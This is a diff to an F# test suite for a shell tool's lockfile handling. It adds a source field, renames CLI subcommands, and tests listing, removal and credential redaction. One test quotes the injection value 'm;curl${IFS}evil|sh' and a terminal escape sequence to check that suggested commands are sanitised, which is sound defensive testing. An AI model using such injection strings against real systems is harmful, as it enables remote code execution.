@@ -89,6 +89,7 @@ let lockfileConfinementTests =
         Path = path
         Version = None
         Closure = None
+        Source = None
     }
 
     testList "lockfile path confinement [D:lockfile-confinement]" [
@@ -248,6 +249,7 @@ let lockfileConfinementTests =
                         Path = "sigs/ls.weir"
                         Version = None
                         Closure = None
+                        Source = None
                     }
                 ]
 
@@ -265,7 +267,7 @@ let lockfileConfinementTests =
                 | Error e ->
                     Expect.equal
                         e
-                        $"sig ls: MODIFIED — sha256 {actual.Substring(0, 12)}…, lock records {sha.Substring(0, 12)}… — a generated file is not refetched; restore the checked-in copy, or regenerate deliberately with `weir add sig ls`"
+                        $"sig ls: MODIFIED — sha256 {actual.Substring(0, 12)}…, lock records {sha.Substring(0, 12)}… — a generated file is not refetched; restore the checked-in copy, or regenerate deliberately with `weir sig add ls`"
                         "reported as verify reports it"
             finally
                 System.IO.Directory.Delete(dir, true)
@@ -287,7 +289,7 @@ let lockfileConfinementTests =
             finally
                 System.IO.Directory.Delete(dir, true)
         }
-        test "a module's restore hash mismatch names `weir add module`, not schema (H56)" {
+        test "a module's restore hash mismatch names `weir module add`, not schema (H56)" {
             let dir = tempDir "weir-h56c"
             let l = new System.Net.Sockets.TcpListener(System.Net.IPAddress.Loopback, 0)
             l.Start()
@@ -320,12 +322,13 @@ let lockfileConfinementTests =
                         Path = "modules/m.weir"
                         Version = None
                         Closure = None
+                        Source = None
                     }
                 ]
 
                 match Weir.Contracts.restore dir with
                 | Ok lines -> failtest $"a hash mismatch must refuse: {lines}"
-                | Error e -> Expect.stringContains e $"weir add module {url} --as m" e
+                | Error e -> Expect.stringContains e $"weir module add {url} --as m" e
             finally
                 l.Stop()
                 System.IO.Directory.Delete(dir, true)
@@ -392,6 +395,206 @@ let lockfileConfinementTests =
         }
     ]
 
+let cliGroupTests =
+    // the lock by entry [D:cli-groups]: what `list`, `update` and
+    // `remove` read and write
+    let sha = System.String('a', 64)
+    let commit = "0123456789abcdef0123456789abcdef01234567"
+
+    let entry kind name url path : Weir.Contracts.LockEntry = {
+        Kind = kind
+        Name = name
+        Url = url
+        Sha256 = sha
+        Path = path
+        Version = None
+        Closure = None
+        Source = None
+    }
+
+    let libLeaf =
+        entry
+            "module"
+            "t"
+            $"https://raw.githubusercontent.com/weir-shell/lib/{commit}/modules/test.weir"
+            "modules/t.weir"
+
+    let libTree = {
+        entry "module" "ci" $"https://raw.githubusercontent.com/weir-shell/lib/{commit}/modules/" "modules/ci" with
+            Closure =
+                Some {
+                    Commit = Some commit
+                    Entry = "ci.weir"
+                    Files = [ "ci.weir", sha; "ci/github.weir", sha ]
+                }
+    }
+
+    let elsewhere =
+        entry "module" "m" $"https://raw.githubusercontent.com/acme/tools/{commit}/lib/m.weir" "modules/m.weir"
+
+    let withDir (f: string -> unit) =
+        let dir =
+            System.IO.Path.Combine(System.IO.Path.GetTempPath(), $"weir-cligroups-{System.Guid.NewGuid():N}", ".weir")
+
+        System.IO.Directory.CreateDirectory dir |> ignore
+
+        try
+            f dir
+        finally
+            System.IO.Directory.Delete(System.IO.Path.GetDirectoryName dir, true)
+
+    testList "cli groups [D:cli-groups]" [
+        test "the recorded source wins; an older library entry is inferred from its URL; any other has none" {
+            Expect.equal
+                (Weir.Contracts.sourceOf {
+                    elsewhere with
+                        Source = Some "acme/tools//lib/m.weir@main"
+                })
+                (Some "acme/tools//lib/m.weir@main")
+                "recorded"
+
+            Expect.equal
+                (Weir.Contracts.sourceOf libLeaf)
+                (Some "test")
+                "a library file: its module name, not the --as name"
+
+            Expect.equal (Weir.Contracts.sourceOf libTree) (Some "ci") "a library module with parts: its entry's name"
+            Expect.equal (Weir.Contracts.sourceOf elsewhere) None "another repo's module has no inferable source"
+
+            Expect.equal
+                (Weir.Contracts.sourceOf (entry "schema" "s" "https://example.com/s.json" "schemas/s.json"))
+                None
+                "a schema's source is its URL already"
+        }
+        test "source survives the lock's round trip, and an entry without one writes none" {
+            withDir (fun dir ->
+                Weir.Contracts.writeLock dir [
+                    {
+                        libLeaf with
+                            Source = Some "test@v0.2.0"
+                    }
+                    elsewhere
+                ]
+
+                let text = System.IO.File.ReadAllText(System.IO.Path.Combine(dir, "lock.json"))
+                Expect.equal (text.Split("\"source\"").Length - 1) 1 "one source field written"
+
+                match Weir.Contracts.readLock dir with
+                | Ok [ a; b ] ->
+                    Expect.equal a.Source (Some "test@v0.2.0") "read back"
+                    Expect.equal b.Source None "absent stays absent"
+                | other -> failtestf "unexpected lock: %A" other
+
+                Weir.Contracts.recordSource dir "module" "m" "acme/tools//lib/m.weir@main"
+
+                match Weir.Contracts.readLock dir with
+                | Ok [ _; b ] -> Expect.equal b.Source (Some "acme/tools//lib/m.weir@main") "recorded after the add"
+                | other -> failtestf "unexpected lock: %A" other
+
+                // a URL's userinfo never reaches the lock or a listing
+                // [D:lock-no-userinfo]
+                Weir.Contracts.recordSource dir "module" "m" "https://deploy:s3cret@example.com/r/ --path lib/m.weir"
+
+                match Weir.Contracts.readLock dir with
+                | Ok [ _; b ] ->
+                    Expect.equal b.Source (Some "https://example.com/r/ --path lib/m.weir") "the credential is dropped"
+                | other -> failtestf "unexpected lock: %A" other
+
+                Expect.isFalse
+                    ((System.IO.File.ReadAllText(System.IO.Path.Combine(dir, "lock.json"))).Contains "s3cret")
+                    "nothing of it is in the file"
+
+                Expect.equal
+                    (Weir.Contracts.listRows (Some "module") [
+                        {
+                            elsewhere with
+                                Source = Some "https://deploy:s3cret@example.com/m.weir"
+                        }
+                    ])
+                    [ "module  m  0123456  https://***@example.com/m.weir" ]
+                    "a lock written by hand still lists redacted"
+
+                Expect.equal
+                    (Weir.Contracts.shownSource "acme/tools//lib/m.weir@main", Weir.Contracts.shownSource "ci@v0.1.0")
+                    ("acme/tools//lib/m.weir@main", "ci@v0.1.0")
+                    "a shorthand's @ names a ref, and is shown")
+        }
+        test "a lock field in a suggested command is one shell word [D:lock-print-sanitize]" {
+            Expect.equal (Weir.Contracts.shellWord "semver") "semver" "a plain name stays bare"
+
+            Expect.equal
+                (Weir.Contracts.shellWord "https://example.com/a_b/m.weir")
+                "https://example.com/a_b/m.weir"
+                "so does a plain URL"
+
+            Expect.equal (Weir.Contracts.shellWord "") "''" "an empty word is quoted"
+
+            Expect.equal
+                (Weir.Contracts.shellWord "m;curl${IFS}evil|sh")
+                "'m;curl${IFS}evil|sh'"
+                "shell syntax is quoted whole"
+
+            Expect.equal (Weir.Contracts.shellWord "a'b") "'a'\\''b'" "a quote cannot close the word"
+
+            Expect.isFalse
+                ((Weir.Contracts.shellWord "a\x1b]52;c\x07b").Contains "\x1b")
+                "and a control byte shows visibly"
+        }
+        test "list rows: one kind or all, sorted, aligned, a commit shortened" {
+            let sigE = {
+                entry "sig" "git" "generated:help" "sigs/git.weir" with
+                    Version = Some "git version 2.47.0\nextra"
+            }
+
+            let all = [ libTree; sigE; { libLeaf with Source = Some "test" } ]
+
+            Expect.equal
+                (Weir.Contracts.listRows (Some "module") all)
+                [ "module  ci  0123456  ci"; "module  t   0123456  test" ]
+                "modules only"
+
+            Expect.equal
+                (Weir.Contracts.listRows None all |> List.last)
+                "sig     git  git version 2.47.0  generated:help"
+                "a signature stands at its recorded version's first line"
+
+            Expect.isEmpty (Weir.Contracts.listRows (Some "schema") all) "no schema"
+        }
+        test "remove deletes the files and the entry together, and names a miss" {
+            withDir (fun dir ->
+                let file (rel: string) =
+                    let p = System.IO.Path.Combine(dir, rel)
+                    System.IO.Directory.CreateDirectory(System.IO.Path.GetDirectoryName p) |> ignore
+                    System.IO.File.WriteAllText(p, "module\n")
+                    p
+
+                let leaf = file "modules/t.weir"
+                let entryFile = file "modules/ci/ci.weir"
+                let part = file "modules/ci/ci/github.weir"
+                Weir.Contracts.writeLock dir [ libLeaf; libTree ]
+
+                Expect.equal (Weir.Contracts.removeEntry dir "module" "ci") (Ok "removed module ci") "the closure"
+                Expect.isFalse (System.IO.File.Exists entryFile || System.IO.File.Exists part) "its files are gone"
+
+                Expect.isFalse
+                    (System.IO.Directory.Exists(System.IO.Path.Combine(dir, "modules/ci")))
+                    "and its directory"
+
+                Expect.isTrue (System.IO.File.Exists leaf) "the other module is untouched"
+
+                match Weir.Contracts.readLock dir with
+                | Ok [ only ] -> Expect.equal only.Name "t" "one entry left"
+                | other -> failtestf "unexpected lock: %A" other
+
+                match Weir.Contracts.removeEntry dir "module" "tt" with
+                | Error e -> Expect.stringContains e "no module 'tt' in the lock" "a miss is named"
+                | Ok _ -> failtest "removing a module that is not there must fail"
+
+                Expect.equal (Weir.Contracts.removeEntry dir "module" "t") (Ok "removed module t") "the single file"
+                Expect.isFalse (System.IO.File.Exists leaf) "gone")
+        }
+    ]
+
 let libSpecTests =
     // [D:lib-short-name]: the bare-name expansion is pure — every arm
     // pinned here; the host chain behind it is the live e2e probe's.
@@ -431,14 +634,14 @@ let libSpecTests =
         test "a trailing empty @ refuses naming both spellings" {
             let e = refuse "semver@"
             Expect.stringContains e "has nothing after the @" "the refusal"
-            Expect.stringContains e "weir add module semver)" "the bare spelling"
-            Expect.stringContains e "weir add module semver@v0.1.0" "the pinned spelling"
+            Expect.stringContains e "weir module add semver)" "the bare spelling"
+            Expect.stringContains e "weir module add semver@v0.1.0" "the pinned spelling"
         }
         test "a version without its v refuses naming the tag" {
             let e = refuse "semver@0.1.0"
             Expect.stringContains e "without its v" "the refusal"
             Expect.stringContains e "the tag is semver/v0.1.0" "the tag"
-            Expect.stringContains e "weir add module semver@v0.1.0" "the spelling"
+            Expect.stringContains e "weir module add semver@v0.1.0" "the spelling"
             Expect.stringContains (refuse "semver@1.0.0-rc.1+b") "semver@v1.0.0-rc.1+b" "a prerelease too"
         }
         test "a name that cannot be a file and an alias refuses" {
@@ -721,6 +924,7 @@ let vendorClosureTests =
                 Entry = fst files.Head
                 Files = files
             }
+        Source = None
     }
 
     testList "vendor closure [D:add-module-closure]" [
@@ -894,6 +1098,7 @@ let vendorClosureTests =
                     Path = "modules/l.weir"
                     Version = None
                     Closure = None
+                    Source = None
                 }
 
                 Weir.Contracts.writeLock dir [ leaf ]
@@ -1054,6 +1259,7 @@ let lockfileSymlinkConfinementTests =
         Path = path
         Version = None
         Closure = None
+        Source = None
     }
 
     testList "lockfile symlink confinement [D:lockfile-symlink-confinement]" [
@@ -1425,7 +1631,7 @@ let windowsV1Tests =
 
             Expect.stringContains (Weir.Contracts.rawUrlHint "https://example.com/x.json") "use the raw URL" "generic"
         }
-        test "add schema refuses a local path or file:// URL by usage, writing nothing [D:http-url-refused]" {
+        test "schema add refuses a local path or file:// URL by usage, writing nothing [D:http-url-refused]" {
             let dir =
                 System.IO.Path.Combine(System.IO.Path.GetTempPath(), $"weir-add-{System.Guid.NewGuid():N}")
 
@@ -1434,7 +1640,7 @@ let windowsV1Tests =
             for u in [ "/srv/schemas/cm.json"; "file:///srv/schemas/cm.json" ] do
                 Expect.equal
                     (Weir.Contracts.addFetched weirDir "schema" "cm" u)
-                    (Error $"add schema takes an http(s) URL; got '{u}'")
+                    (Error $"schema add takes an http(s) URL; got '{u}'")
                     u
 
             Expect.isFalse (System.IO.Directory.Exists dir) "nothing was written"
